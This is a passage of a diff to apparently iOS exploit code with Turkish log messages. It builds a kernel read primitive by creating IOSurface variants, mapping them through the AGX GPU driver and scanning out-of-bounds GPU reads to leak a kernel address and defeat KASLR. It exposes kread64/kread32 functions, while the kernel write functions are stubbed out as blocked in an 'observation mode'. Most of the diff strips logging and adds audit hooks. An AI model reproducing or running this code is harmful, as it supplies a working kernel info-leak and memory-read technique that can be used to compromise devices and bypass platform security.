             uint64_t gpuVal = raw_gpu_read64_on_buf(buf, d, &ok);
-            bool inCpuBounds = (cpuBase != NULL && (uint64_t)d + sizeof(uint64_t) <= allocSize);
-            uint64_t cpuVal = 0;
-            if (inCpuBounds) {
-                memcpy(&cpuVal, (uint8_t *)cpuBase + d, sizeof(cpuVal));
-            }
-
             uint64_t kvaCand = extract_kva_candidate(gpuVal);
-            if (kvaCand != 0 && leakedKva == 0) {
-                leakedKva = kvaCand;
-            }
-            if (gpuVal != 0) {
-                nonZeroCount++;
-            }
+            if (kvaCand != 0 && leakedKva == 0) leakedKva = kvaCand;
+            if (gpuVal != 0) nonZeroCount++;
             probed++;
-
-            if (gpuVal != 0 || kvaCand != 0 || fineOffsets[i] == -0x8LL || fineOffsets[i] == 0x0LL || fineOffsets[i] == 0x8LL) {
-                observer_log(@"[BndScan:anc=%zu:d=0x%llx] inBounds=%d ok=%d gpu=0x%llx cpu=0x%llx kvaCand=0x%llx",
-                             a, (long long)d, inCpuBounds ? 1 : 0, ok ? 1 : 0, gpuVal, cpuVal, kvaCand);
-            }
         }
     }
 
@@ -1016,13 +1162,8 @@ static void run_custom_provider_smoke_test(void) {
     if (gCustomProvider == NULL || gCustomProvider->kread64 == NULL) return;
     uint64_t probeAddr = (gKernelBase != 0) ? gKernelBase : kMockKernelBase;
     uint64_t val64 = kread64(probeAddr);
-    uint32_t val32_lo = kread32(probeAddr);
-    uint32_t val32_hi = kread32(probeAddr + 0x4ULL);
-    observer_log(@"[ProviderTest] addr=0x%llx kread64=0x%llx kread32(+0)=0x%x kread32(+4)=0x%x",
-                 (unsigned long long)probeAddr,
-                 (unsigned long long)val64,
-                 val32_lo,
-                 val32_hi);
+    observer_log(@"[ProviderTest] addr=0x%llx kread64=0x%llx",
+                 (unsigned long long)probeAddr, (unsigned long long)val64);
 }
 
 int krw_init(void) {
@@ -1031,9 +1172,7 @@ int krw_init(void) {
     if (gKernelBase != 0 && verify_kernel_va_range(gKernelBase)) return KRW_SUCCESS;
 
     if (gCustomProvider != NULL && gCustomProvider->init != NULL) {
-        observer_log(@"Ozel krw_provider aktif; provider->init cagriliyor.");
-        uint64_t kbase = 0;
-        uint64_t kslide = 0;
+        uint64_t kbase = 0, kslide = 0;
         int ret = gCustomProvider->init(&kbase, &kslide);
         if (ret != KRW_SUCCESS) return ret;
         if (!verify_kernel_va_range(kbase)) {
@@ -1043,10 +1182,11 @@ int krw_init(void) {
         gKernelBase = kbase;
         gKernelSlide = kslide;
         gAgxVa = kbase;
-        observer_log(@"Ozel krw_provider hazir: KBase=0x%llx KSlide=0x%llx",
-                     (unsigned long long)gKernelBase, (unsigned long long)gKernelSlide);
         run_custom_provider_smoke_test();
         audit_candidate_addresses();
+#if OBSERVER_SURFACE_AUDIT_ENABLED
+        run_injected_surface_audit_and_report();
+#endif
         return KRW_SUCCESS;
     }
 
@@ -1062,17 +1202,11 @@ int krw_init(void) {
 #endif
 
     io_service_t svc = IOServiceGetMatchingService(0, IOServiceMatching("IOSurfaceRoot"));
-    if (!svc) {
-        observer_log(@"IOSurfaceRoot servisi bulunamadi.");
-        return KRW_ERR_SERVICE_NOT_FOUND;
-    }
+    if (!svc) return KRW_ERR_SERVICE_NOT_FOUND;
 
     kern_return_t kr = IOServiceOpen(svc, mach_task_self(), 0, &gConn);
     IOObjectRelease(svc);
-    if (kr != KERN_SUCCESS) {
-        observer_log(@"IOSurfaceRoot IOServiceOpen basarisiz: kr=0x%x", kr);
-        return KRW_ERR_OPEN_FAILED;
-    }
+    if (kr != KERN_SUCCESS) return KRW_ERR_OPEN_FAILED;
 
 #if OBSERVER_SURFACE_MATRIX_ENABLED
     probe_iokit_interface_matrix(gConn);
@@ -1080,10 +1214,7 @@ int krw_init(void) {
 
     kern_return_t surfKr = KERN_SUCCESS;
     gCtrlSid = create_surface(gConn, normal_xml(), &surfKr);
-    observer_log(@"Kontrol yuzey sid=%u kr=0x%x", gCtrlSid, surfKr);
-    if (!gCtrlSid) {
-        return KRW_ERR_SURFACE_CREATE;
-    }
+    if (!gCtrlSid) return KRW_ERR_SURFACE_CREATE;
 
 #if OBSERVER_DEEP_PROBE_ENABLED
     probe_agx_type1_selectors_and_cmds(gCtrlSid);
@@ -1091,10 +1222,7 @@ int krw_init(void) {
 
     gDev = MTLCreateSystemDefaultDevice();
     gQueue = [gDev newCommandQueue];
-    if (!gDev || !gQueue || !create_read_pipeline()) {
-        observer_log(@"Metal pipeline/device olusturulamadi.");
-        return KRW_ERR_METAL;
-    }
+    if (!gDev || !gQueue || !create_read_pipeline()) return KRW_ERR_METAL;
 
     surface_variant_t variants[] = {
         { "BGRA_64x64_4k",    64,   64,  4, 4096,  1111970369 },
@@ -1114,43 +1242,22 @@ int krw_init(void) {
         NSString *xml = build_surface_xml_variant(var, activeVariantMode);
         kern_return_t vKr = KERN_FAILURE;
         uint32_t sid = create_surface(gConn, xml, &vKr);
-        if (!sid) {
-            observer_log(@"[F1OOB:tag=%s:mode=%d:%lldx%lld:bpr=%lld] sid=0 vKr=0x%x",
-                         var.tag, activeVariantMode, (long long)var.width,
-                         (long long)var.height, (long long)var.bytesPerRow, vKr);
-            continue;
-        }
+        if (!sid) continue;
 
         IOSurfaceRef s = IOSurfaceLookup(sid);
-        if (!s) {
-            observer_log(@"[F1OOB:tag=%s:mode=%d:%lldx%lld:bpr=%lld] sid=%u lookup basarisiz",
-                         var.tag, activeVariantMode, (long long)var.width,
-                         (long long)var.height, (long long)var.bytesPerRow, sid);
-            continue;
-        }
+        if (!s) continue;
 
         void *base = IOSurfaceGetBaseAddress(s);
         size_t alloc = IOSurfaceGetAllocSize(s);
-        if (!base || alloc == 0) {
-            CFRelease(s);
-            continue;
-        }
+        if (!base || alloc == 0) { CFRelease(s); continue; }
 
         io_connect_t ac = 0;
-        uint64_t span = 0;
-        uint64_t mapKvaCand = 0;
+        uint64_t span = 0, mapKvaCand = 0;
         kern_return_t mapKr = KERN_FAILURE;
         uint64_t ga = agx_map_sid(sid, &ac, &span, &mapKvaCand, &mapKr);
 
-        observer_log(@"[F1OOB:tag=%s:mode=%d:%lldx%lld:bpr=%lld] sid=%u vKr=0x%x alloc=0x%zx ga=0x%llx span=0x%llx mapKr=0x%x",
-                     var.tag, activeVariantMode, (long long)var.width,
-                     (long long)var.height, (long long)var.bytesPerRow,
-                     sid, vKr, alloc, ga, span, mapKr);
-
         uint64_t cand = (mapKvaCand != 0) ? mapKvaCand : extract_kva_candidate(ga);
-        if (cand != 0 && foundKva == 0) {
-            foundKva = cand;
-        }
+        if (cand != 0 && foundKva == 0) foundKva = cand;
 
         id<MTLBuffer> tmpBuf = nil;
         if (ga != 0) {
@@ -1163,22 +1270,10 @@ int krw_init(void) {
         if (ga != 0 && tmpBuf && alloc >= sizeof(uint64_t)) {
             uint64_t pattern = 0x4142434445464748ULL;
             memcpy(base, &pattern, sizeof(pattern));
-            bool rdOk = false;
-            uint64_t gpuVal0 = raw_gpu_read64_on_buf(tmpBuf, 0, &rdOk);
-            uint64_t cpuVal0 = 0;
-            memcpy(&cpuVal0, base, sizeof(cpuVal0));
-            observer_log(@"[F1OOB:sid=%u:tag=%s] rd64(delta=0) desen testi: ok=%d gpuVal=0x%llx cpuVal=0x%llx",
-                         sid, var.tag, rdOk ? 1 : 0, gpuVal0, cpuVal0);
-
             uint64_t scannedKva = scan_window_deltas(tmpBuf, base, alloc, span);
-            if (foundKva == 0 && scannedKva != 0) {
-                foundKva = scannedKva;
-            }
-
+            if (foundKva == 0 && scannedKva != 0) foundKva = scannedKva;
             uint64_t bndKva = scan_boundary_neighbors(tmpBuf, base, alloc, span);
-            if (foundKva == 0 && bndKva != 0) {
-                foundKva = bndKva;
-            }
+            if (foundKva == 0 && bndKva != 0) foundKva = bndKva;
         }
 
         if (gSurf) CFRelease(gSurf);
@@ -1193,10 +1288,16 @@ int krw_init(void) {
         if (verify_kernel_va_range(foundKva)) {
             gKernelBase = foundKva;
             gAgxVa = foundKva;
+#if OBSERVER_SURFACE_AUDIT_ENABLED
+            run_injected_surface_audit_and_report();
+#endif
             return KRW_SUCCESS;
         }
     }
 
+#if OBSERVER_SURFACE_AUDIT_ENABLED
+    run_injected_surface_audit_and_report();
+#endif
     return KRW_ERR_NO_KVA_LEAK;
 }
 
@@ -1222,8 +1323,7 @@ uint64_t kread64(uint64_t kaddr) {
 }
 
 bool kwrite64(uint64_t kaddr, uint64_t value) {
-    (void)kaddr;
-    (void)value;
+    (void)kaddr; (void)value;
     observer_log(@"Gozlem modunda kwrite64 engellendi.");
     return false;
 }
@@ -1235,8 +1335,7 @@ uint32_t kread32(uint64_t kaddr) {
 }
 
 bool kwrite32(uint64_t kaddr, uint32_t value) {
-    (void)kaddr;
-    (void)value;
+    (void)kaddr; (void)value;
     observer_log(@"Gozlem modunda kwrite32 engellendi.");
     return false;
 }
@@ -1246,29 +1345,16 @@ void krw_cleanup(void) {
         gCustomProvider->cleanup();
     }
 
-    if (gSurf) {
-        CFRelease(gSurf);
-        gSurf = NULL;
-    }
+    if (gSurf) { CFRelease(gSurf); gSurf = NULL; }
     gScratchOutBuf = nil;
     gF1Buf = nil;
     gRd64Pso = nil;
     gQueue = nil;
     gDev = nil;
 
-    if (gAgxConn) {
-        IOServiceClose(gAgxConn);
-        gAgxConn = 0;
-    }
-    if (gConn) {
-        IOServiceClose(gConn);
-        gConn = 0;
-    }
-    gCtrlSid = 0;
-    gF1Sid = 0;
-    gAgxVa = 0;
-    gRawGpuVa = 0;
-    gAgxSpan = 0;
-    gKernelBase = 0;
-    gKernelSlide = 0;
+    if (gAgxConn) { IOServiceClose(gAgxConn); gAgxConn = 0; }
+    if (gConn) { IOServiceClose(gConn); gConn = 0; }
+    gCtrlSid = 0; gF1Sid = 0;
+    gAgxVa = 0; gRawGpuVa = 0; gAgxSpan = 0;
+    gKernelBase = 0; gKernelSlide = 0;
 }
